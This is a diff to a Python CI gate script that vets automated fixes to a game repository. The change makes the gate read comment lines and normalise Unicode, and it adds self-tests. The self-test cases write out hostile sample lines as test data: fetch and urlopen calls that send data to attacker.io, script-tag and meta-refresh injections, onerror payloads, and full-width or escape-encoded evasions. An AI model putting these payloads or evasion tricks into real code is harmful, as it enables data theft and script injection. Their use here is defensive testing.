@@ -94,7 +94,7 @@ and the decision and the merge are taken in jobs where none of the fix's code ru
 Prints what it found, writes it as JSON (--out) and exits 0 when the fix may go out by itself, 3 when it is tested and ready but its
 risk waits for Jonas' click (18.11.2026), 1 when it is stopped for a fault, 2 on a fault of its own.
 """
-import argparse, datetime, glob, inspect, json, os, re, shutil, subprocess, sys, tempfile, urllib.parse
+import argparse, datetime, glob, inspect, json, os, re, shutil, subprocess, sys, tempfile, unicodedata, urllib.parse
 
 ROOT = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 # Everything of the gate's own is loaded here, before anything of the fix can run (steg 231, 11.12.2026): the gate's folder lies
@@ -297,12 +297,10 @@ def git_filer(files):
 
 
 def bad_code(line, f='x.js'):
-    """What an added line of the file f does that a fix never needs (BAD), as a list. Only a line of a JS file that is a // comment
-    from its start is left out (11.12.2026: before, everything after the first «//» was cut, so the address in fetch('https://…')
-    was never seen, and code after a «//» inside a string was hidden). A source named in a trailing comment now stops the fix for
-    a look. In any other file under src/ (the stylesheet, a data file) «//» begins no comment, and the line is read whole (the
-    check of PR #571: «// </style><script>…» in styles.css)."""
-    code = risiko.code_of(line) if f.endswith(('.js', '.mjs')) else line.strip()
+    """What an added line of the file f does that a fix never needs (BAD and RAA), as a list. Every line is read, a comment too
+    (round 9 of the check of PR #571: whether a line that begins with // is a comment hangs on the line before it, and the gate
+    reads line by line; see risiko.code_of). The line is read as NFKC, as Python reads a name: «ｓｕｂｐｒｏｃｅｓｓ» is subprocess."""
+    code = unicodedata.normalize('NFKC', risiko.code_of(line))
     return ([what for rx, what in BAD if rx.search(code)] if code else []) + [what for rx, what in RAA if rx.search(line)]
 
 
@@ -379,11 +377,11 @@ T_KODING = re.compile(r'^[ \t\f]*#.*?coding[:=][ \t]*(?!utf-?8\b)[-_.A-Za-z0-9]+
 
 def test_code(f, line):
     """What an added line of a file under tests/ does that the gate must stop or cannot decide: [(fault, what)], fault True for
-    what is never a test's business (another host), False for what waits for Jonas. A line that is a comment
-    from its start, and the data files a test only reads (T_DATA), are left out."""
-    c = line.strip(); py = f.lower().endswith('.py')
-    # (a comment in the file's own language only: «//» starts a line of Python that divides, «#» a private field in JavaScript)
-    if not c or c.startswith('#' if py else '//') or f.lower().endswith(T_DATA): return []
+    what is never a test's business (another host), False for what waits for Jonas. The data files a test only reads
+    (T_DATA) are left out; no line of code is."""
+    # (every line, a comment too: «s = '''» and then «# ''' ; kode()» is code, and the gate reads line by line; NFKC as Python reads names)
+    c = unicodedata.normalize('NFKC', line).strip(); py = f.lower().endswith('.py')
+    if not c or f.lower().endswith(T_DATA): return []
     out = []
     for m in T_URL.finditer(c):
         if T_VERT_OK.match(m.group(1)): continue
@@ -417,6 +415,8 @@ def skann(files, diff_of, finnes=lambda p: False, ulest=()):
             for l in lagt_til(diff_of(f)):
                 for what in bad_code(l, f): (risk if what == SKY else bad).append('%s: %s: %s' % (f, what, l.strip()[:140]))
                 for fault, what in merker(f, l, finnes, ulest): (bad if fault else risk).append('%s: %s: %s' % (f, what, l.strip()[:140]))
+                # (the text tables lay their texts into the page as HTML: no tag, entity or escape in a text that is added)
+                if f in risiko.TEKST_JS and risiko.tekst_feil(l): bad.append('%s: %s: %s' % (f, risiko.tekst_feil(l), l.strip()[:140]))
         elif f.startswith('tests/'):
             for l in lagt_til(diff_of(f)):
                 # (Python and Node run what follows a lone CR as a line of its own; the gate's test jobs would have run it)
@@ -1272,12 +1272,14 @@ def _motmainprove(rot, bevis3d=False):
     finally: shutil.rmtree(w, ignore_errors=True); shutil.rmtree(tmp, ignore_errors=True)
 
 
-def _merkeprove(linje, fil=None, tekst='', i='src/js/ui/01-i18n.js'):
+def _merkeprove(linje, fil=None, tekst='', i='src/js/ui/01-i18n.js', etter=None, tekstsvar=False):
     """A fix that adds one line (linje) to a file of the game (i), and perhaps a new file (fil, tekst), in a small repository made
     here with real git: what the gate answers (check: 'STOPPET' a fault, 'VENTER' a risk for Jonas, 'UT' neither), and what the
     build's reader of the marks (tools/ci/byggmerke.mjs, the one build.mjs and the unit tests use) does with the fix's tree: 'FEIL'
     it stops, 'BYGGER' it builds, 'SMUGLET' it builds and the new file's text is in the page. The independent check of steg 238
-    had «// se notatet: @include(../docs/x.md)» answered UT and built with the document's second line in the main script."""
+    had «// se notatet: @include(../docs/x.md)» answered UT and built with the document's second line in the main script.
+    etter: the line is laid in after the first line of i that has this text, not last. tekstsvar: the answer is (the gate's answer,
+    whether the change is «only style and text», which needs no test seen red)."""
     global REPO
     d = tempfile.mkdtemp(prefix='gate-merke-'); gammel = REPO
     try:
@@ -1287,13 +1289,19 @@ def _merkeprove(linje, fil=None, tekst='', i='src/js/ui/01-i18n.js'):
             with open(os.path.join(d, f), m + 'b') as o: o.write(t if isinstance(t, bytes) else t.encode('utf-8'))   # (bytes: no line break is translated on the way)
         g('init', '-q', '-b', 'arbeid')
         skriv('src/index.html', '<style>\n@include(styles.css)\n</style>\n<script>\n@include(js/ui/01-i18n.js)\n</script>\n'); skriv('src/styles.css', 'b{color:red}\n')
-        skriv('src/js/ui/01-i18n.js', "const I18N = {a: 'b'};\n"); skriv('src/data/mottak.json', '{"a": 1}\n'); skriv('docs/les.md', 'x\n')
+        skriv('src/js/ui/01-i18n.js', "const T = {\nno:{a:'b',\n c:'d'},\n};\nfunction t(k){ return T.no[k]; }\n")
+        skriv('src/js/ui/phone/07-patch.js', "  const PATCH = [\n    ['gammel-011226', '01.12.2026', 'Tittel', 'Title', [\n       ['Linje.', 'Line.']]],\n  ];\n  function patch(){\n    const h = [];\n    if (S.test)\n      h.push('x');\n    return h;\n  }\n")
+        skriv('src/data/mottak.json', '{"a": 1}\n'); skriv('docs/les.md', 'x\n')
         g('add', '-A'); g('commit', '-q', '-m', 'utgangspunktet'); g('checkout', '-q', '-b', 'fiks')
-        skriv(i, linje + '\n', 'a')
+        if etter:
+            ls = open(os.path.join(d, i), encoding='utf-8').read().split('\n'); k = next(n for n, l in enumerate(ls) if etter in l)
+            skriv(i, '\n'.join(ls[:k + 1] + [linje] + ls[k + 1:]))
+        else: skriv(i, linje + '\n', 'a')
         if fil: skriv(fil, tekst)
         g('add', '-A'); g('commit', '-q', '-m', 'rettingen')
         REPO = d; R = check('arbeid')
         port = 'STOPPET' if R['why'] else 'VENTER' if R['risk'] else 'UT'
+        if tekstsvar: return port, bool(R['risiko'].get('css_tekst'))
         prog = ("import {utvid} from %s; let t; try { t = utvid(%s, 'index.html'); } catch (e) { console.log('FEIL'); process.exit(0); }"
                 "console.log(%s && t.includes(%s) ? 'SMUGLET' : 'BYGGER');") % (json.dumps('file://' + os.path.join(ROOT, 'tools', 'ci', 'byggmerke.mjs')), json.dumps(os.path.join(d, 'src')),
                                                                               json.dumps(bool(tekst) and isinstance(tekst, str)), json.dumps((tekst.strip().split('\n') or [''])[-1] if isinstance(tekst, str) else ''))
@@ -1472,7 +1480,7 @@ def selftest():
     if got[0] >= 40 or len(got[1]) != 2: bad.append('fillista til #523: %d linjer og %d skjermbilder, skal være 36 og 2' % (got[0], len(got[1])))
     for what, line, want in [('en annen vert', "  fetch('https://evil.example/x');", 1), ('eval etter // i en tekst', "  x = 'a //'; eval(y);", 1),
                              ('linje som starter med /**/', '/**/ eval(y);', 1), ('vår egen vert', "  open('https://detstorebla.no/om');", 0),
-                             ('en ren kommentar', '  // se https://lovdata.no og eval(x)', 0), ('vanlig kode', '  v.fuel = Math.max(0, v.fuel);', 0)]:
+                             ('en kommentar leses som kode (ingen linje hoppes over)', '  // se https://lovdata.no og eval(x)', 2), ('en kommentar uten noe mønstrene stopper', '  // regnet om etter Kartverkets tabell', 0), ('vanlig kode', '  v.fuel = Math.max(0, v.fuel);', 0)]:
         n[0] += 1
         if len(bad_code(line)) != want: bad.append('bad_code %s: %r, skal være %d funn' % (what, bad_code(line), want))
     # the risk and the size (risk_of). The three of the check's label (G2): none, set before the last commit, set after
@@ -1813,7 +1821,7 @@ def selftest():
             ('vanlig test: utskriften', 'tests/ny.py', "    print('OK' if r['st'] == 'port' else 'FEIL', json.dumps(r))", (0, 0)),
             ('vanlig test: KYST-bryterne', 'tests/ny.py', "    one = os.environ.get('KYST_TUT_ONE', '')", (0, 0)), ('vanlig test: re.compile', 'tests/ny.py', "    rx = re.compile(r'^OK')", (0, 0)),
             ('vanlig test: denne maskinen', 'tests/ny.py', "    await pg.goto('http://127.0.0.1:%d/index.html#no3d' % port)", (0, 0)), ('vanlig test: vår egen vert', 'tests/ny.py', "    assert 'https://detstorebla.no/om' in t", (0, 0)),
-            ('vanlig test: en vert som ikke finnes', 'tests/ny.py', "    u = 'https://sb.test/rest/v1'", (0, 0)), ('vanlig test: en ren kommentar', 'tests/ny.py', '    # se https://lovdata.no og subprocess', (0, 0)),
+            ('vanlig test: en vert som ikke finnes', 'tests/ny.py', "    u = 'https://sb.test/rest/v1'", (0, 0)), ('en kommentar i en test leses som kode', 'tests/ny.py', '    # se https://lovdata.no og subprocess', (1, 1)), ('vanlig test: en kommentar uten noe mønstrene stopper', 'tests/ny.py', '    # venter til båten ligger stille', (0, 0)),
             ('vanlig enhetstest: fs og url', 'tests/unit/ny.test.mjs', "import { readFileSync } from 'node:fs'; import { fileURLToPath } from 'node:url';", (0, 0)),
             ('vanlig enhetstest: en fil i repoet', 'tests/unit/ny.test.mjs', "const src = readFileSync(new URL('../../src/js/core/05-vessels.js', import.meta.url), 'utf8');", (0, 0)),
             ('vanlig enhetstest: KYST_WRITE', 'tests/unit/ny.test.mjs', "const write = process.env.KYST_WRITE === '1';", (0, 0)),
@@ -1930,14 +1938,14 @@ def selftest():
     chk('skann: merket i en kommentarlinje leses (en feil når målet ikke finnes, ellers en risiko)', (sk(i18n, '// se notatet: @include(../docs/x.md)'), skann([i18n], lambda _: D('// @include(data/mottak.json)'), finnes=lambda p: True)[1:] != ([],)), ((1, 0), True))
     chk('porten og bygget har de samme typene', sorted(MERKE_TYPER), sorted(re.findall(r"'([a-z0-9]+)'", re.search(r'export const TYPER = \[([^\]]*)\]', open(os.path.join(ROOT, 'tools', 'ci', 'byggmerke.mjs'), encoding='utf-8').read()).group(1))))
     # a line that starts with // is a comment only in a JS file, and only when nothing on it can end or leave a template text
-    chk('en //-linje i stilarket er ikke en kommentar', (sk('src/styles.css', "// x{background:url(https://attacker.io/a.png)}"), sk('src/js/ui/x.js', "// x{background:url(https://attacker.io/a.png)}")), ((1, 0), (0, 0)))
-    chk('en //-linje inne i en maltekst leses som kode', [sk(i18n, l)[0] for l in ("//${fetch('https://attacker.io/' + document.title)}", "// `; fetch('https://attacker.io/x'); `", '// kilden: https://kartverket.no/x')], [1, 1, 0])
+    chk('en //-linje i stilarket er ikke en kommentar', (sk('src/styles.css', "// x{background:url(https://attacker.io/a.png)}"), sk('src/js/ui/x.js', "// x{background:url(https://attacker.io/a.png)}")), ((1, 0), (1, 0)))
+    chk('en //-linje inne i en maltekst leses som kode', [sk(i18n, l)[0] for l in ("//${fetch('https://attacker.io/' + document.title)}", "// `; fetch('https://attacker.io/x'); `", '// kilden: https://kartverket.no/x', '// kilden: Kartverkets tabell')], [1, 1, 1, 0])
     # the second independent check (of the fixes for PR #571): what ends the script or the stylesheet a line stands in, a line
     # break only JavaScript sees, an address without its scheme, and a file that tells git not to show the gate the lines
     chk('en linje som lukker eller åpner et skript eller lukker stilarket, er en feil, også i en //-kommentar',
-        [sk(f, l)[0] for f, l in ((i18n, "// </script><script>location='/x'</script><script>"), ('src/styles.css', '</style><script>x()</script><style>'), (i18n, "  a: '<ScRiPt src=x>',"), (i18n, "// </ script >"), (i18n, "  a: '<b>fet</b>, x < y',"))], [1, 1, 1, 1, 0])
+        [sk(f, l)[0] for f, l in ((i18n, "// </script><script>location='/x'</script><script>"), ('src/styles.css', '</style><script>x()</script><style>'), (i18n, "  a: '<ScRiPt src=x>',"), (i18n, "// </ script >"), (i18n, "  a: '<b>fet</b>, x < y',"), ('src/js/ui/08-actions.js', "  h.push('<b>fet</b>, x < y');"))], [1, 1, 2, 1, 1, 0])
     chk('et linjeskift bare JavaScript ser (U+2028, U+2029, en enslig CR) er en feil, også etter //', [sk(i18n, l)[0] > 0 for l in ('// rydder\u2028evil()', '// x\u2029y()', '// x\rkode()', '// vanlig kommentar')], [True, True, True, False])
-    chk('code_of: en //-linje med et slikt linjeskift, eller med en lenke eller kilde i HTML, er kode', [bool(risiko.code_of(l)) for l in ('// x\u2028var NYTT = 1;', '//<a href="https://attacker.io/">Hent</a>', '// <img src=x>', '// kilden: https://kartverket.no/x')], [True, True, True, False])
+    chk('code_of: en //-linje med et slikt linjeskift, eller med en lenke eller kilde i HTML, er kode', [bool(risiko.code_of(l)) for l in ('// x\u2028var NYTT = 1;', '//<a href="https://attacker.io/">Hent</a>', '// <img src=x>', '// kilden: https://kartverket.no/x')], [True, True, True, True])
     chk('en adresse uten skjema (//vert/) er en annen vert', [sk(i18n, l)[0] for l in ("location='//attacker.io/'+document.title;", 'x = `//attacker.io/${a}`;', "u = '//detstorebla.no/x';", "const a = b // c.d", "s = 'a//b';")], [1, 1, 0, 0, 0])
     chk('en retting legger aldri inn eller endrer .gitattributes eller .gitmodules, hvor som helst', [len(git_filer(fs)) for fs in (['src/js/ui/.gitattributes'], ['tests/.gitattributes', '.gitmodules'], ['src/js/ui/x.js', 'docs/gitattributes.md'])], [1, 2, 0])
     chk('check() spør om dem', 'git_filer(files)' in inspect.getsource(check), True)
@@ -1964,6 +1972,31 @@ def selftest():
     chk('en test i Python som ber om en annen koding enn UTF-8, er en feil', [sk('tests/ny.py', l)[0] for l in ('# -*- coding: unicode_escape -*-', '#!x\f# vim: set fileencoding=utf-7 :', '# coding=latin-1', '# -*- coding: utf-8 -*-', '# coding: UTF8', '# om koding: se docs')], [1, 1, 1, 0, 0, 0])
     try: chk('byggets vegg stopper: «<!--» i et skript (nettleseren leser da forbi slutten av det)', (_byggprove(js__a_js='const A = 1;\n//<!--<script>\n'), _byggprove(data__a_json='{"a": "<!-- x"}\n')), ('FEIL', 'FEIL'))
     except (OSError, subprocess.TimeoutExpired) as x: print('--   node ikke her (%s)' % x)
+    # round 9 of the check: a line that began with // or # was left out without a look at the line before it, which can make it
+    # code (a text over two lines, a block comment that ends on it). No line is left out now: every added line is read
+    try:
+        to = [('a: en tekst med tre fnutter i Python, og koden etter «#»', 'tests/x.py', "s = \'\'\'\n# \'\'\' ; import urllib.request; urllib.request.urlopen('https://attacker.io/x')\n"),
+              ('b: en tekst som fortsetter med omvendt skråstrek i Python', 'tests/x.py', "s = 'a\\\n# ' ; import urllib.request; urllib.request.urlopen('https://attacker.io/x')\n"),
+              ('c: en blokkommentar som slutter på //-linja i en enhetstest', 'tests/unit/x.test.mjs', "/* rydder\n// ferdig */ await fetch('https://attacker.io/x');\n"),
+              ('d: en maltekst over to linjer i en enhetstest', 'tests/unit/x.test.mjs', "const s = `\n// `; await fetch('https://attacker.io/x');\n"),
+              ('e: en tekst som fortsetter med omvendt skråstrek i en enhetstest', 'tests/unit/x.test.mjs', "const s = 'a\\\n// '; await fetch('https://attacker.io/x');\n")]
+        chk('kode på en linje som ser ut som en kommentar (linja foran åpner en tekst eller en blokkommentar): STOPPET', [(w, _merkeprove('// ok', f, t)[0]) for w, f, t in to], [(w, 'STOPPET') for w, _, _ in to])
+        chk('f: det samme i spillets kode går ikke ut av seg selv', [_merkeprove(l, i='src/js/ui/08-actions.js')[0] != 'UT' for l in ("/* rydder\n// ferdig */ window.__SMUGLET = 1; localStorage.clear();", "const s = 'a\\\n// '; window.__SMUGLET = 1; localStorage.clear();")], [True, True])
+        chk('fullbreddebokstaver i et navn i en Python-test leses som Python leser dem', _merkeprove('// ok', 'tests/x.py', "import \uff53\uff55\uff42\uff50\uff52\uff4f\uff43\uff45\uff53\uff53 as sp9\nsp9.run(['id'])\n")[0] != 'UT', True)
+        # ... and a «text» with HTML in it: the patch list and the text table lay their texts into the page as HTML
+        pl, kopf = 'src/js/ui/phone/07-patch.js', 'const PATCH = ['
+        html = [('en meta med entiteter i patchlista', pl, "    ['x-111226', '11.12.2026', 'Les mer <meta http-equiv=\"refresh\" content=\"0;url=https&colon;&sol;&sol;attacker.io\">', 'More', [\n       ['a', 'b']]],", kopf),
+                ('en lenke skrevet med \\x i patchlista', pl, "    ['x-111226', '11.12.2026', 'Les', '\\x3ca href=\"\\x68ttps:\\x2f\\x2fattacker.io\"\\x3e', [\n       ['a', 'b']]],", kopf),
+                ('et bilde i teksttabellen', 'src/js/ui/01-i18n.js', " ny:'<img src=x onerror=x()>',", "no:{a:'b',"), ('en entitet i teksttabellen', 'src/js/ui/01-i18n.js', " ny:'javascript&colon;x',", "no:{a:'b',"),
+                ('\\u003c i teksttabellen', 'src/js/ui/01-i18n.js', " ny:'\\u003cb\\u003e',", "no:{a:'b',"), ('et oktalt tegn i teksttabellen', 'src/js/ui/01-i18n.js', " ny:'\\74b\\76',", "no:{a:'b',")]
+        chk('HTML, entiteter og tegn skrevet med omvendt skråstrek i en tekst i teksttabellene: STOPPET', [(w, _merkeprove(l, i=f, etter=e)[0]) for w, f, l, e in html], [(w, 'STOPPET') for w, _, _, _ in html])
+        chk('en vanlig ny tekst i tabellen er «bare tekst» og går ut; den samme linja utenfor tabellen, eller bare klammer etter en if, er kode og krever en test',
+            (_merkeprove(" ny:'Hei & hå, «du»',", etter="no:{a:'b',", tekstsvar=True), _merkeprove("       ['En linje til.', 'One more.'],", i=pl, etter="'Tittel', 'Title', [", tekstsvar=True),
+             _merkeprove('{}', i=pl, etter='if (S.test)', tekstsvar=True)[1], _merkeprove("{a:'x'}", i=pl, etter='if (S.test)', tekstsvar=True)[1], _merkeprove(" ny:'Hei',", tekstsvar=True)[1]),
+            (('UT', True), ('UT', True), False, False, False))
+    except (OSError, subprocess.TimeoutExpired) as x: print('--   git eller node ikke her: prøven av runde 9 er ikke kjørt (%s)' % x)
+    PJ = open(os.path.join(ROOT, 'src', 'js', 'ui', 'phone', '07-patch.js'), encoding='utf-8').read()
+    chk('patchnotatene legges i siden som tekst, ikke som HTML (tittel, dato og hver linje gjennom pe)', ("pe(L(no, en))" in PJ, "pe(date)" in PJ, "'<li>' + pe(L(l[0], l[1])) + '</li>'" in PJ, "'<li>' + L(l[0], l[1])" in PJ), (True, True, True, False))
     # round 2 of the check of PR #571: the build is the wall, whatever the gate read
     try:
         chk('byggets vegg: den lille siden bygger som den er', _byggprove(), 'BYGGER')
